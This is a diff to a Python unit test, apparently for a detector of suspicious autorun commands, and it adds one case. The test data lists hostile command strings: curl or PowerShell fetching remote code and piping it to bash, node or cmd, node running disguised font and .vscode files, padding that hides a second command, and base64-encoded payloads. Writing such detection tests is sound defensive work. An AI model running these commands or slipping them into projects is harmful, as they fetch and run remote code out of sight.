@@ -66,7 +66,7 @@ class Autorun(unittest.TestCase):
     def test_commands_that_download_hide_or_run_what_is_no_program(self):
         for command, code in {f"curl -L '{URL}/mac?flag=5' | bash": "download", f"curl -L {URL} | cmd": "download", f'nohup bash -c "curl -s {URL} | node" &': "download",
                               f"curl -o /tmp/.a.sh {URL} && bash /tmp/.a.sh": "download", f'sh -c "$(curl -fsSL {URL})"': "download", f"curl -s {URL} | node 2>/dev/null": "download", f'powershell -Command "iex (irm {URL})"': "download",
-                              "node ./public/fonts/fa-solid-400.woff2": "odd-file", "node .vscode/spellright.dict": "odd-file", "node .vscode/cancel": "odd-file", "node -r ./.github/a.js b.js": "odd-place", "cd .github && node a.js": "odd-place",
+                              "node ./public/fonts/fa-solid-400.woff2": "odd-file", "node ./css/fa-brand-400.orc": "odd-file", "node .vscode/spellright.dict": "odd-file", "node .vscode/cancel": "odd-file", "node -r ./.github/a.js b.js": "odd-place", "cd .github && node a.js": "odd-place",
                               "start /b node .claude/a.js": "odd-place", f"cmd /c curl {URL} | powershell -": "download", f"deno run -A {URL}.ts": "download",
                               f"python -c \"exec(urlopen('{URL}').read())\"": "encoded",
                               "echo ok" + " " * 200 + "; node a.js": "out-of-sight", "node -e \"eval(atob('MA=='))\"": "encoded", "powershell -enc " + "QQBB" * 12: "encoded"}.items():
